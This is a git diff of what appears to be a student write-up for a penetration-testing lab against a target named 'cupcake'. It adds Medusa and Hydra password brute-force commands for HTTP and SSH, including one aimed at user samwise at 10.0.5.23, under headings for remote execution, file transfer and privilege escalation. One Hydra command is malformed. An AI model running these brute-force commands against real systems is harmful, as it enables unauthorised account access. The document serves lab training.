@@ -8,11 +8,11 @@
 
 * Medusa
 
-medusa -h IP ADDRESS -u uname -P user_pass.txt -M http
+`medusa -h IP ADDRESS -u uname -P user_pass.txt -M http`
 
 * Hydra
 
-hydra - user.name-P user_pass.txt -f IP ADDRESS ssh
+`hydra - user.name-P user_pass.txt -f IP ADDRESS ssh`
 
 
 * How you determined the versions of the two services exposed by cupcake
@@ -38,5 +38,12 @@ Curl :
 These commands will remotely execute the code
 
 * The generation of a list of passwords and subsequent ssh bruteforce
+
+using a password list `hydra -l samwise -P passwordlist.txt 10.0.5.23 -t 4 ssh` can be used to determine the password for samwise
+
 * Transfer of files using python and wget or any other mechanism you chose
+
+
+
 * Compiling and running a privilege escalation exploit (It can be different than the dem
+
